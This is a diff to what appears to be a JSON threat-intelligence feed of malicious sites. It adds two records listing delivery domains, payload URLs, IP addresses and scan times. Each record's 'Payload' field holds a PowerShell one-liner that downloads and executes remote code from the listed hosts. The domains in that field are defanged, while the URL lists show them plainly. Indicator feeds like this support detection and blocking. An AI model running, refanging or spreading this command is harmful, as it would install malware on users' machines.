@@ -1,5 +1,62 @@
 [
   {
+    "UrlDomain": "ec2-18-208-215-155.compute-1.amazonaws.com",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "lovezramexar.info",
+      "cloflare-codes.beer",
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "18.208.215.155"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxmiu7nw04ym0omllu5io9w8",
+    "ScannedAt": "2026-12-14T00:15:25.506000+00:00"
+  },
+  {
+    "UrlDomain": "americanbanditjewelry.com",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h",
+      "https://americanbanditjewelry.com/"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxmiops204v40omlgtuv7gdm",
+    "ScannedAt": "2026-12-14T00:11:09.097000+00:00"
+  },
+  {
     "UrlDomain": "lauramarrone.ar",
     "DeliveryUrl": [
       "sentrydb.org",
